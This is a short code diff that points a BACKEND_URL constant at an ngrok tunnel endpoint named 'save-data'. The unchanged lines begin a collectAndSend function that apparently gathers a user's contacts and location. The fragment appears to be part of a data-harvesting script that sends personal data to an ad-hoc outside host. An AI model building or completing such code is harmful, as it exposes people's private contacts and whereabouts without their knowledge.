@@ -1,5 +1,4 @@
-const BACKEND_URL = "https://bright-coyote.ngrok-free.app/save-data"; // CHANGE to your ngrok address
-
+const BACKEND_URL = "https://186121886614.ngrok-free.app/save-data";
 async function collectAndSend() {
   let contactsText = '';
   let locationText = '';
